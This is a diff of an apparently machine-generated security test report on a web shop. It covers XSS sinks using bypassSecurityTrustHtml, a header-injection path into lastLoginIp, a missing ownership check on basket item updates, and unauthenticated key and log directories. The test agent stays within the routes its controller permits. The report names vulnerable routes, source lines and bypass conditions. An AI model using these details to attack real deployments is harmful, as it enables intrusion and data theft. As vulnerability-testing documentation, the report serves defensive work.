-The finding's parts disagree on whether a password hash is returned. The observed excerpts (steps 2 and 11) contain no password or totpSecret field. This contradicts the High-severity claim of a hash leak. The exposure observed is email, role, lastLoginIp and profile fields.
-Follow-up question: Do the full by-id and list bodies contain a password or totpSecret key? Please state the finding's impact only for the fields actually observed.
+The server-side composition (step 3-4) shows email is passed through a vowel-substitution transform before being used for order/review lookups, but username and memory caption appear to flow through untransformed into userData. This was not verified against an actual stored value to confirm the server does not HTML-escape these fields before responding, which is the core premise of the finding (the brief explicitly states 'the server's escaping of userData was not read').
+Follow-up question: Does source review of routes/dataExport.ts or models/user.ts and models/memory.ts show any escaping/sanitization applied to username or memory.caption before they are embedded in the JSON response, confirming the premise that the server returns these fields unescaped?
 ```
 
 #### Evidence review
@@ -2174,9 +1737,92 @@ Review not started: no confirmed variant to present.
 
 </details>
 
-<a id="details-t-063"></a>
+<a id="details-t-039"></a>
 <details>
-<summary>T-063: test plan, the test agent's explanation, evidence review</summary>
+<summary>T-039: test plan, the test agent's explanation, evidence review</summary>
+
+**Test agent's explanation** (not proof)
+
+```text
+The finding states the write path and server-side sanitization for product descriptions were not shown. Source review confirms the PUT /api/Products/:id route is commented out (disabled) in server.ts, and POST /api/Products requires authorization but is not an evidenced route tied to this finding's description-update flow; attempting it was refused by the controller as outside the finding's declared/evidenced routes. No GET page renders attacker-controlled description content reachable via an evidenced write, and no server-side sanitization behavior could be checked. Without an evidenced, permitted write path to alter a product description, the bypassSecurityTrustHtml sink at search-result.component.ts:113 could not be exercised end-to-end, so no browser_check proof of payload execution could be obtained.
+```
+
+**Other observations** (not verified)
+
+```text
+server.ts shows PUT /api/Products/:id is commented out, and POST /api/Products requires isAuthorized() but its relationship to editing an existing product's description was not evidenced in served source for this finding.
+The attempted POST /api/Products write was refused by the controller as not matching the finding's declared or evidenced routes.
+Prerequisite read: GET /rest/products/search, a request this finding's test needed but the assessment does not name (VER-047).
+```
+
+#### Technical QA
+
+clear. 1 technical reviews and 0 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
+
+```text
+No unresolved technical objections in the reviewed attempts.
+QA interpretation from review 1. Step 3 (observed). server.ts shows the only write route capable of altering an existing product's description, PUT /api/Products/:id, is commented out/disabled, and DELETE is denyAll; no enabled update route for product descriptions is evidenced.
+QA interpretation from review 1. Step 9 (observed). An attempt to use POST /api/Products to inject a payload into description was refused by the controller because that route is not declared/evidenced for this finding (route_ids empty in both instances), confirming no permitted write path was available to exercise the sink.
+QA interpretation from review 1. Step 6 (observed). GET /rest/products/search confirms descriptions are served as plain strings from existing seed data, with no attacker-controlled content present, consistent with the absence of an evidenced write path.
+```
+
+#### Evidence review
+
+Not-reviewed after 0 of 2 correction rounds and 0 reviews. The review judges how the evidence is presented, not the verdict. No screenshot was shown to a model.
+
+```text
+Review not started: no confirmed variant to present.
+```
+
+</details>
+
+<a id="details-t-093"></a>
+<details>
+<summary>T-093: test plan, the test agent's explanation, evidence review</summary>
+
+**Test agent's explanation** (not proof)
+
+```text
+The sink at last-login-ip.component.ts:40 uses bypassSecurityTrustHtml on payload.data.lastLoginIp from the decoded JWT, which would execute injected HTML/script if the stored value contains markup. However, the server-side route that populates this value (routes/saveLoginIp.ts) passes the attacker-influenced header through security.sanitizeSecure(), which recursively strips HTML tags via sanitizeHtml before persisting it, unless the httpHeaderXssChallenge feature flag is enabled (an internal challenge-mode bypass unrelated to the attacker path). No tool here can set a custom request header (true-client-ip) to attempt the injection, and check_prerequisite only accepts conditions tied to recorded runtime steps, not source analysis, so the challenge-flag state could not be confirmed either way. Without the ability to (a) set the custom header that controls lastLoginIp server-side, or (b) confirm the httpHeaderXssChallenge flag state, the attacker-controlled path into the sink cannot be exercised or ruled out with the available tooling. No request carrying the marker was sent, and no browser_check executed the payload, so confirmation is not possible; but the control (sanitizeSecure stripping HTML) also was not empirically bypassed, so a negative verdict is not established either.
+```
+
+**Other observations** (not verified)
+
+```text
+Sink at last-login-ip.component.ts:40 bypasses Angular sanitization via bypassSecurityTrustHtml on a JWT claim.
+Server-side routes/saveLoginIp.ts sanitizes the true-client-ip header value via sanitizeSecure() before storing as lastLoginIp, unless httpHeaderXssChallenge is enabled.
+Tooling available in this session cannot set custom HTTP headers (e.g., true-client-ip) required to attempt the injection at its origin.
+check_prerequisite cannot evaluate the httpHeaderXssChallenge flag state since it requires a recorded runtime step, and no such step exists.
+GET /rest/saveLoginIp was refused as out of scope for this finding's declared routes/prerequisite rules.
+```
+
+#### Technical QA
+
+clear. 2 technical reviews and 1 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
+
+```text
+No unresolved technical objections in the reviewed attempts.
+QA interpretation from review 1. Step 3 (observed). routes/saveLoginIp.ts shows true-client-ip header is used raw only when challenges.httpHeaderXssChallenge is enabled; otherwise security.sanitizeSecure() is applied before storage.
+QA interpretation from review 1. Step 5 (open). lib/insecurity.ts confirms sanitizeSecure recursively strips HTML via sanitizeHtmlLib, but the test did not check whether httpHeaderXssChallenge is enabled in the active configuration, leaving the actual reachability of the unsanitized path unresolved.
+QA interpretation from review 2. Step 1 (observed). Sink confirmed: lastLoginIp from decoded JWT is passed to bypassSecurityTrustHtml, bypassing Angular sanitization.
+QA interpretation from review 2. Step 3 (observed). saveLoginIp.ts reads true-client-ip header; if httpHeaderXssChallenge is not enabled, the value is passed through sanitizeSecure before persisting, which would strip injected markup.
+QA interpretation from review 2. Step 5 (observed). sanitizeSecure recursively strips HTML via sanitizeHtml, blocking the control-bypass path unless the challenge flag is enabled.
+QA interpretation from review 2. Step 9 (open). The http_request attempt to reach saveLoginIp with a controlled header was refused as out of route scope, and no check_prerequisite call could establish the httpHeaderXssChallenge flag state, leaving attacker-controlled reachability of the sink unresolved.
+```
+
+#### Evidence review
+
+Not-reviewed after 0 of 2 correction rounds and 0 reviews. The review judges how the evidence is presented, not the verdict. No screenshot was shown to a model.
+
+```text
+Review not started: no confirmed variant to present.
+```
+
+</details>
+
+<a id="details-t-094"></a>
+<details>
+<summary>T-094: test plan, the test agent's explanation, evidence review</summary>
 
 **Test agent's explanation** (not proof)
 
@@ -2190,17 +1836,15 @@ needs-attention. 2 technical reviews and 1 correction rounds for this variant; t
 
 ```text
 Technical objections remain; correction rounds or test steps are exhausted.
-QA interpretation from review 2. Step 2 (observed). server.ts registers /encryptionkeys and /support/logs with serveIndex and file handlers, with no authentication middleware visible. Only verify.accessControlChallenges() is applied on logs, and it is a challenge tracker, not an access check.
-QA interpretation from review 2. Step 2 (open). The runtime behavior and the handler implementations remain unobserved, so unauthenticated file content disclosure is unconfirmed.
 
-Source at server.ts shows /encryptionkeys and /support/logs registered with serveIndex and serveKeyFiles/serveLogFiles and no auth middleware. No request has been sent, so runtime content disclosure is unobserved. The only other step was a tooling failure.
-Follow-up question: Can you GET /encryptionkeys/ and /support/logs/ unauthenticated to list files, then GET a listed file by name and record status, content-type and a body excerpt?
+The recorded result stems from a refused model call. No test step reached the tracking route, the server-side handling of the id parameter, or the innerHtml sink. No marker was generated and no browser_check ran. The proposed inconclusive verdict is not backed by any actual attempt against this variant.
+Follow-up question: Can you use read_source/find_source to read the server handler that returns orderId for a tracked id, and the component code around line 49, to establish whether the id value is echoed back unmodified?
 
-The handlers serveKeyFiles/serveLogFiles were not read. They might filter names, return 403, or serve only the listing. Unauthenticated success alone does not distinguish an intended-public route from a missing check.
-Follow-up question: Can you read serveKeyFiles and serveLogFiles source, repeat the file request as account-1 and admin-1 as controls, and request a nonexistent name and a traversal-style name as negative controls?
+The proof contract requires browser_check to observe execution of a generated marker on the evidenced route; a source read alone cannot confirm this CWE-79 finding. No such attempt has been recorded yet.
+Follow-up question: Can you load the tracking route in browser_check with a generated harmless marker as the id value and record whether the marker executes in the DOM?
 
-It is unknown whether the directories hold files and whether the running config mounts these routes. There is some chance the logs directory is empty at startup.
-Follow-up question: Does check_prerequisite confirm the routes are active at http://127.0.0.1:3000, and which file names appear in the listing?
+If the server looks up a stored order rather than echoing the raw id (e.g., validates/maps the id to a fixed record), the innerHtml sink would not be attacker-reachable via this route, which would be a valid negative result rather than inconclusive.
+Follow-up question: Does the server response's orderId field vary with or reflect the raw id query value, or is it always drawn from a fixed/validated server-side record regardless of injected characters?
 ```
 
 #### Evidence review
@@ -2213,77 +1857,35 @@ Review not started: no confirmed variant to present.
 
 </details>
 
-<a id="details-t-005"></a>
+<a id="details-t-095"></a>
 <details>
-<summary>T-005: test plan, the test agent's explanation, evidence review</summary>
-
-**Test plan** (assumptions are not proof)
-
-```yaml
-- step: 1
-  path: /api/Addresss/:id
-  hypothesis: Another normal account can change an address owned by account-1 via PUT /api/Addresss/:id because
-    no ownership check exists.
-```
-
-#### Technical QA
-
-not-reviewed. 0 technical reviews and 0 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
-
-```text
-No proposed conclusion was reviewed.
-```
-
-#### Evidence review
-
-Not-reviewed after 0 of 2 correction rounds and 0 reviews. The review judges how the evidence is presented, not the verdict. No screenshot was shown to a model.
-
-```text
-Review not started: no confirmed variant to present.
-```
-
-</details>
-
-<a id="details-t-028"></a>
-<details>
-<summary>T-028: test plan, the test agent's explanation, evidence review</summary>
-
-**Test plan** (assumptions are not proof)
-
-```yaml
-- step: 3
-  path: /api/BasketItems/:id
-  hypothesis: PUT /api/BasketItems/:id lacks ownership check, allowing one account to modify another account's basket
-    item by id
-```
+<summary>T-095: test plan, the test agent's explanation, evidence review</summary>
 
 **Test agent's explanation** (not proof)
 
 ```text
-Source confirms quantityCheckBeforeBasketItemUpdate (routes/basketItems.ts:68) loads the basket item by id only, via BasketItemModel.findOne({where:{id: req.params.id}}), with no comparison to the caller's basket, matching the finding. However, the required cross-identity write-proof could not be completed within the remaining budget: the owner (account-1) could not create a marker-bearing BasketItems record because (a) a string marker in quantity was rejected by the stock/limit check (step 8), and (b) numeric marker attempts were blocked by the marker-placement constraint (VER-014) or by the BasketId ownership check in POST /api/BasketItems itself (step 11, 'Invalid BasketId'), since account-1's actual bid was not confirmed to equal the basket id used. Without a successful owner creation step bearing the marker, no read-back, cross-account PUT with second_marker, or owner re-read could be executed, so the required proof chain (owner creation -> owner read -> cross-account change -> owner re-read) is incomplete. The code-level evidence is consistent with the finding, but no successful runtime write/read chain was obtained to confirm exploitation end-to-end within the allotted request/decision budget.
+The finding concerns models/product.ts:54 where the description setter skips sanitization when restfulXssChallenge is enabled. Source review confirms the setter behavior and that /api/Products POST is registered with security.isAuthorized() in server.ts:399. However, repeated attempts to send the write (POST /api/Products with a description payload) were refused by the controller as having no matching route for this finding's declared resources, and derive_request was also refused because a source search (not a declaring route read with proper form/link evidence) was not accepted as sufficient evidence for this specific write path. Without an accepted write to /api/Products, the payload could never be stored, and without stored content there is no page to browser_check for execution. No alert executed in any browser_check because none could be attempted. The render sink (where product descriptions are displayed, e.g. search results page using bypassSecurityTrustHtml) was identified in frontend source but was never reached with injected content. Therefore neither storage nor execution of the required marker expression was demonstrated at runtime.
 ```
 
 **Other observations** (not verified)
 
 ```text
-routes/basketItems.ts quantityCheckBeforeBasketItemUpdate performs findOne by id only, with no ownership comparison to the caller's basket (source evidence).
-POST /api/BasketItems enforces that the BasketId in the request body matches the caller's own bid (steps 8, 11), which complicated creating a markable test resource under the owner identity within the remaining budget.
-A string marker in the quantity field triggered the stock/limit validation (step 8), and subsequent attempts to use a numeric marker were blocked either by the VER-014 marker-placement rule or by the BasketId ownership check (steps 10, 11).
-Prerequisite read: GET /rest/user/whoami, a request this finding's test needed but the assessment does not name (VER-047).
-Prerequisite read: GET /rest/basket/1, a request this finding's test needed but the assessment does not name (VER-047).
+models/product.ts:54 conditionally skips sanitizeSecure when restfulXssChallenge flag is enabled (source-confirmed, not runtime-confirmed)
+server.ts:399 registers POST /api/Products behind security.isAuthorized() (source-confirmed)
+frontend/search-result.component.ts:113 uses bypassSecurityTrustHtml on product descriptions, a plausible render sink (source-confirmed, not runtime-confirmed)
+All attempts to POST a test product carrying the required marker were refused by the tool controller as outside this finding's permitted routes/resources
+No write succeeded, so no browser_check for payload execution could be performed
 ```
 
 #### Technical QA
 
-clear. 2 technical reviews and 1 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
+clear. 1 technical reviews and 0 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
 
 ```text
 No unresolved technical objections in the reviewed attempts.
-QA interpretation from review 1. Step 8 (observed). POST /api/BasketItems with a non-numeric quantity marker was rejected with HTTP 400 by the per-product quantity/stock-limit check, confirming that field cannot carry an opaque string marker.
-QA interpretation from review 1. Step 5 (open). whoami for account-1 returned an empty user object, leaving open whether the identity used in later steps actually corresponds to the basket (UserId 1) treated as account-1's own.
-QA interpretation from review 2. Step 1 (observed). Source confirms quantityCheckBeforeBasketItemUpdate (routes/basketItems.ts:68) loads the BasketItem by id only (findOne where id=req.params.id) and never compares item.BasketId to the caller's bid; if req.body.quantity is absent it calls next() immediately with no ownership check at all, matching the CWE-639 finding.
-QA interpretation from review 2. Step 8 (observed). Owner's attempt to create a marker-bearing BasketItems record via POST failed because the per-user stock/quantity limit check rejected a non-numeric quantity value before any marker could be embedded.
-QA interpretation from review 2. Step 11 (open). A follow-up POST attempt to embed the marker separately was rejected by the create endpoint's own BasketId-ownership check ('Invalid BasketId'), meaning the test never reached the actual cross-account PUT on the vulnerable update handler; with 0 remaining test steps and correction rounds, this chain cannot be completed, and the inconclusive verdict is the correct outcome given the exhausted budget rather than a refutation of the finding.
+QA interpretation from review 1. Step 5 (observed). POST /api/Products write attempt was refused as having no matching route within this finding's declared scope (proof_contract.routes = 'no route in this finding'), confirming the write path cannot be exercised under this finding's proof contract.
+QA interpretation from review 1. Step 6 (observed). derive_request for the same write path was refused because only a source search (not a read_source-cited declaring route) was offered as evidence, and no declaring form/link was available to derive a request from.
+QA interpretation from review 1. Step 8 (observed). A second attempt to reach POST /api/Products with the XSS marker payload was again refused as out of this finding's route scope, confirming the earlier refusal was not a one-off and no route is available to store the payload.
 ```
 
 #### Evidence review
@@ -2296,14 +1898,15 @@ Review not started: no confirmed variant to present.
 
 </details>
 
-<a id="details-t-055"></a>
+<a id="details-t-096"></a>
 <details>
-<summary>T-055: test plan, the test agent's explanation, evidence review</summary>
+<summary>T-096: test plan, the test agent's explanation, evidence review</summary>
 
 **Other observations** (not verified)
 
 ```text
 Evidence rendering stopped at the execution deadline; screenshots may be missing.
+Derived request: GET /, resolved from the source before the test. Reason: routes/dataErasure.ts:23 registers it for a handler of models/user.ts
 ```
 
 #### Technical QA
